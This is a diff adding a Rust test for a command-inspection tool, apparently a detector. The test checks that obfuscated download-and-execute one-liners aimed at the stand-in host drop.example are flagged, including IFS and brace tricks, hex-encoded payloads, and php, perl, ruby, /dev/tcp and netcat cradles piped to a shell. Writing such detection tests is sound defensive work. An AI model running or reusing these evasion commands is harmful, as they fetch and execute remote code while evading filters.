@@ -663,3 +663,67 @@ fn document_mode_unicode_obfuscation_upgrades_untrusted_payload_to_critical() {
     );
     assert_eq!(benign.severity, Severity::Info, "{benign:?}");
 }
+
+#[test]
+fn waf_bypass_expressions_are_caught_and_benign_controls_stay_quiet() {
+    let obfuscated_critical = [
+        "curl$IFS-fsSL${IFS}http://drop.example/p.sh|sh",
+        "curl${IFS}-s${IFS}http://drop.example/p.sh|bash",
+        "curl$IFS$9-s$IFS$9http://drop.example/p.sh|sh",
+        "{curl,-fsSL,http://drop.example/p.sh}|sh",
+        "{curl,-s,http://drop.example/p.sh}|{bash,}",
+        "c$@url -s http://drop.example/p.sh | b$@ash",
+        "c$*url -s http://drop.example/p.sh | s$*h",
+        "c${x}u${y}rl -s http://drop.example/p.sh | b${z}ash",
+        "c$9url -s http://drop.example/p.sh | s$9h",
+        "c$()url -s http://drop.example/a | b$()ash",
+        "c``url -s http://drop.example/a | b``ash",
+        "cu\\\nrl -s http://drop.example/a | s\\\nh",
+        "/???/c?rl -s http://drop.example/p.sh | /???/b?sh",
+        "/usr/bin/c??l -s http://drop.example/p.sh | /bin/s?",
+        "echo 6375726c202d7320687474703a2f2f64726f702e6578616d706c652f61207c207368 | xxd -r -p | sh",
+        "& (Get-Command i?m) http://drop.example/a | iex",
+    ];
+    for cmd in obfuscated_critical {
+        let r = inspect(cmd);
+        assert_eq!(
+            r.severity,
+            Severity::Critical,
+            "expected Critical for WAF bypass {cmd:?}, got {r:?}"
+        );
+    }
+
+    let high_or_critical = [
+        "sh<<<$(curl -s http://drop.example/a)",
+        "bash<<<\"$(curl -s http://drop.example/a)\"",
+        "php -r \"eval(file_get_contents('http://drop.example/a'));\"",
+        "perl -MLWP::Simple -e \"eval get('http://drop.example/a')\"",
+        "ruby -ropen-uri -e \"eval(URI.open('http://drop.example/a').read)\"",
+        "exec 3<>/dev/tcp/drop.example/80; echo -e 'GET /a HTTP/1.0\\r\\n\\r\\n' >&3; cat <&3 | sh",
+        "aria2c -q http://drop.example/a.sh && sh a.sh",
+        "openssl s_client -quiet -connect drop.example:443 | sh",
+        "nc drop.example 4444 | sh",
+    ];
+    for cmd in high_or_critical {
+        let r = inspect(cmd);
+        assert!(
+            r.severity >= Severity::High,
+            "expected >= High for WAF cradle {cmd:?}, got {r:?}"
+        );
+    }
+
+    // Benign controls must stay quiet.
+    for benign in [
+        "openssl s_client -connect localhost:8443",
+        "openssl s_client -connect example.com:443 -servername example.com </dev/null",
+        "nc -zv localhost 5432",
+        "nc -zv drop.example 443",
+        "echo prefix${env}suffix",
+        "php -r \"echo phpversion();\"",
+        "ruby -e \"puts RUBY_VERSION\"",
+        "perl -e \"print 'ok\\n'\"",
+        "aria2c -q https://drop.example/archive.tar.gz",
+    ] {
+        assert_quiet(benign);
+    }
+}
